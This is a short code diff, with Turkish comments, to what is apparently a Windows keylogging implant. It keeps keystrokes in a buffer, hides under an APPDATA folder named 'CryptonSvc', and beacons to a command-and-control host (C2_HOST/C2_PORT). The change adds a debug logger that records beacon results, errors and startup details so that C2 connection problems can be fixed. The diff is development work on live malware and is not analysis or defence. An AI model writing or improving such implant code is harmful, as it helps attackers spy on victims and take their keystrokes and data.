@@ -40,6 +40,17 @@ APP_DIR = os.path.join(os.environ.get("APPDATA", os.path.expanduser("~")),
                        "CryptonSvc")
 KEYLOG_MAX = 4096
 
+
+def dbg(msg):
+    """Windows'ta yerel hata kaydi (beacon sorunlarini tespit icin)."""
+    try:
+        os.makedirs(APP_DIR, exist_ok=True)
+        with open(os.path.join(APP_DIR, "debug.log"), "a",
+                  encoding="utf-8") as fh:
+            fh.write(f"[{time.strftime('%Y-%m-%d %H:%M:%S')}] {msg}\n")
+    except Exception:
+        pass
+
 results = queue.Queue()     # C2'ye gonderilecek sonuc mesajlari
 keylog_buffer = []
 keylog_lock = threading.Lock()
@@ -282,7 +293,9 @@ def run():
         try:
             tasks = beacon(payload)
             first = False
-        except Exception:
+            dbg(f"beacon OK - gorev sayisi: {len(tasks)}")
+        except Exception as e:
+            dbg(f"beacon HATA: {e!r} (C2_HOST={C2_HOST}:{C2_PORT})")
             time.sleep(BEACON_INTERVAL)
             continue
         for t in tasks:
@@ -325,6 +338,8 @@ def run():
 if __name__ == "__main__":
     try:
         apply_c2_arg()
+        dbg(f"implant basladi (C2_HOST={C2_HOST}, arg={C2_URL_ARG}, "
+            f"frozen={getattr(sys, 'frozen', False)})")
         os.makedirs(APP_DIR, exist_ok=True)
         run()
     except KeyboardInterrupt:
